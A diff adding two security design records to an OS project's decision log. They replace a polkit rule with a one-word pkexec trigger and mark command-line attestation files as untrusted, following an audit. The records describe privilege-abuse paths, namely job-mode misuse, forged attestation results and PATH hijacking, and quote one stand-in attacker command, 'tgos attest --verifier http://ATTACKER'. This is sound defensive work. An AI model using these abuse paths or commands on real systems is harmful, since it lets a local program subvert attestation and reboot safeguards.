@@ -95,6 +95,8 @@ Open decisions that only the project's owner can take are not recorded here unti
 | [D-066](#d-066) | A CA restricted to `2.23.133.8.12` may issue EK certificates, but only under Intel's On-Die CA | accepted | 2026-12-15 |
 | [D-062](#d-062) | One desktop notice at the login when this start does not meet the anti-cheat requirements | accepted | 2026-12-15 |
 | [D-063](#d-063) | From stock Bazzite to TGOS: a program of its own writes TGOS's update rule, then `bootc switch` | accepted | 2026-12-15 |
+| [D-073](#d-073) | The dashboard starts its units through a pkexec trigger with one word, not through a polkit rule for `manage-units` | accepted | 2026-12-15 |
+| [D-074](#d-074) | Attestation files named on the command line are untrusted; the pkexec dialog for `tgos` shows the command line; programs by absolute path | accepted | 2026-12-15 |
 
 ## Records
 
@@ -1687,3 +1689,95 @@ Open decisions that only the project's owner can take are not recorded here unti
   has tried it on a TGOS PC. (2) A recipe that changes the owner of the library: on a drive that holds other things it changes more than the games. (3) No check, only a paragraph: the causes look alike to the person (Steam shows "not installed" for most of them).
 - **Consequences:** The person runs the printed command. The recipe is useful only where Steam's list exists. Whether the messages are right on a PC is [UNTESTED] (KI-76).
 - **Evidence:** [docs/linux-annoyances.md](linux-annoyances.md), `tests/test_game_drives.py`, [record](../evidence/fixes/everyday-tweaks/README.md).
+
+### D-073
+
+**The dashboard starts its units through a pkexec trigger with one word, not through a polkit rule for `manage-units`**
+
+- **Status:** accepted. **[UNTESTED]** with a real polkitd, pkexec and systemd.
+- **Decided:** 2026-12-15 (E-153), after the second audit's H-1 (KI-95).
+- **Context:** the dashboard's Refresh and Run attestation start `tgos-status.service` and `tgos-attest.service`, and the
+  user of the active local session must be able to do that without a password (INV-18). Until now a polkit rule said yes to
+  systemd's `org.freedesktop.systemd1.manage-units` for `start` and `restart` of the two units. systemd gives polkit only the
+  unit and the verb for that action (seen in systemd 255; 262 not read), so the yes also covered the job mode the caller
+  chose: `--job-mode=flush` cancels every queued job of the system, a reboot included (after `tgos-mode general --reboot`
+  that leaves General selected with no undo, the case INV-14 needs), `replace-irreversibly` makes a reboot fail while the
+  job runs, and `ignore-dependencies` drops the unit's ordering.
+- **Decision:** no polkit rule for `manage-units`. A pkexec helper, `/usr/libexec/tgos/tgos-dashboard-trigger`
+  (`packaging/dashboard/tgos-dashboard-trigger`, `python3 -I`, imports nothing of TGOS), accepts exactly one argument,
+  `status` or `attest`, and runs `/usr/bin/systemctl start --job-mode=fail` for the unit itself, waiting for the job as
+  before. Its polkit action `org.tgos.dashboard.trigger` is `yes` for the active local session and `no` for inactive and
+  remote sessions (so no dialog appears there either), with `exec.path` pinned to the helper. The dashboard runs it as
+  `/usr/bin/pkexec /usr/libexec/tgos/tgos-dashboard-trigger status|attest`. The `restart` verb, which the dashboard never
+  used, is gone, and so is `systemctl --no-ask-password` (polkit never asks for the trigger). The image build stops when
+  the installed trigger does not refuse a job mode.
+- **Rejected alternatives and why:**
+  1. Keep the rule and narrow it by a detail: systemd passes no detail for the job mode, so a rule cannot tell `flush` from
+     `replace`.
+  2. A polkit rule that checks the caller's program (`subject` or a spawned check): polkit's rules see the subject's user,
+     session and groups, not the command line of `systemctl`; a program of the user can call systemd's D-Bus interface
+     directly.
+  3. A D-Bus or socket-activated service of TGOS's own that starts the units: more code running as root and a new interface
+     to secure, for two words.
+  4. Let the dashboard ask for an administrator's password for Refresh: the auditor's and the user's aim was that these
+     two stay without a password, and the boot snapshot is often stale after a login (KI-01).
+  5. `--job-mode=replace` in the trigger (systemctl's default, what the dashboard's `systemctl start` used before, and the
+     auditor's suggestion): it reverses jobs that are already queued and not irreversible, for the unit and for what its
+     transaction pulls in (`network-online.target` and what that wants for `tgos-attest.service`, `sysinit.target`, and a
+     stop of `shutdown.target` by the default `Conflicts=`), for example while root isolates to `rescue.target`. `fail`
+     refuses such a start instead, and still joins a start job of the unit that is already queued (the boot snapshot), so
+     the dashboard loses nothing it needs. This is systemd's documented meaning of the modes; neither was tried here.
+- **Consequences:** an ordinary user can still start the two units as often as the units' start limits allow
+  (`StartLimitBurst`), as before, and the attestation unit still runs for minutes. `systemctl start tgos-status.service` as
+  that user now asks for an administrator's password (systemd's default). The trigger is found by the window only at
+  `/usr/libexec/tgos`; an installation with another `LIBEXECDIR` falls back to `pkexec` of the `tgos` CLI, which asks for an
+  administrator's password. What a lab run must show is listed in the record.
+- **Evidence:** E-153, [record](../evidence/audit-2026-12-15/second-audit/fixes/dashboard.md),
+  [audit](../evidence/audit-2026-12-15/second-audit/helper-audit.md); `tests/test_audit2_dashboard.py`;
+  [INV-18](security-invariants.md#inv-18).
+
+### D-074
+
+**Attestation files named on the command line are untrusted; the pkexec dialog for `tgos` shows the command line; programs by absolute path**
+
+- **Status:** accepted. **[UNTESTED]** with a real polkitd and pkexec.
+- **Decided:** 2026-12-15 (E-153), after the second audit's H-2 and H-3 (KI-98, KI-99).
+- **Context:** a program that runs as the desktop user can change how the user starts the dashboard (a desktop entry in
+  `~/.local/share/applications`, an alias, an autostart entry) and can put programs first in `PATH` (`~/.local/bin`). With
+  `--attestation-file` and `--attestation-conf` it made the window show its own signed result as "MET - physical TPM",
+  valid and current, next to the root helper's status, with the actions on. The polkit action for `pkexec /usr/bin/tgos`
+  had one fixed message for any arguments, so `tgos attest --verifier http://ATTACKER` looked like the dashboard's own
+  request. The window ran `pkexec` and `systemctl` by name and found `tgos` through `PATH`.
+- **Decision:**
+  1. A result or verifier key named with `--attestation-file` or `--attestation-conf` is shown as UNTRUSTED TEST DATA, with
+     an error notice, and is never checked or used (never usable or current, so the Games page does not use it either). Run
+     attestation and both mode switches are off; Refresh stays, because it only has root measure this machine again. The
+     status source stays what it is. This is the treatment `--status-file` and `--testing-env-run-dir` already get.
+  2. The message of `org.tgos.dashboard.run-tgos` ends with `$(command_line)`, as polkit's default for pkexec does; the
+     requirement stays `auth_admin`, not kept.
+  3. The window runs `/usr/bin/pkexec`, `/usr/libexec/tgos/tgos-dashboard-trigger`, `/usr/libexec/tgos/tgos-mode`, and
+     `tgos` as `/usr/bin/tgos` or `/usr/local/bin/tgos` (the first that is an executable file), never through `PATH`.
+- **Rejected alternatives and why:**
+  1. For the options, read both files only when root owns them and nobody else can write them (as `read_root_json` does):
+     the tests run as root, where every temporary file is root's, so they could not show the fault; and a root-owned old
+     result (in `evidence/` or an old deployment) would still be shown as this machine's.
+  2. Bind a result to this PC's AK (`subject.ak_name` against `/var/lib/tgos/ak.pub`): once the options are untrusted, only
+     root's agent and helper write the files the dashboard uses, so the binding adds nothing against an ordinary user; and
+     after the agent makes a new AK a genuine result would be shown as foreign until the next attestation. Left as a
+     remaining point of KI-98.
+  3. Drop the action `org.tgos.dashboard.run-tgos`, so that polkit's own message applies: the same effect, but the dialog
+     loses the TGOS icon and description, and `tests/test_dashboard_packaging.py` and INV-18 name the action.
+  4. A helper with a fixed grammar for each operation of `tgos` (as `tgos-mode` and the trigger): on a TGOS image the
+     window already uses only those; `pkexec /usr/bin/tgos` is left for `ujust tgos-status`, `ujust tgos-mode` and
+     installations without the helpers. A program of the same user can still ask pkexec for any program under polkit's
+     default message, so a narrower TGOS action would not take that away; what matters is that the dialog names the
+     command.
+  5. Absolute paths also in the `ujust` recipes and the desktop entries: they run in the user's own shell or from the
+     user's own desktop entries, which a program of the same user can change anyway; the tests of the recipes put a stand-in
+     `pkexec` first in `PATH`.
+- **Consequences:** `--attestation-file` and `--attestation-conf` no longer show a usable result in development or
+  screenshots; a usable result needs root's `/etc/tgos/attestation.conf`. The dialog for `pkexec /usr/bin/tgos` is longer.
+  An installation of the CLI outside `/usr/bin` and `/usr/local/bin` is not found by the window.
+- **Evidence:** E-153, [record](../evidence/audit-2026-12-15/second-audit/fixes/dashboard.md),
+  [audit](../evidence/audit-2026-12-15/second-audit/helper-audit.md); `tests/test_audit2_dashboard.py`;
+  [INV-18](security-invariants.md#inv-18).
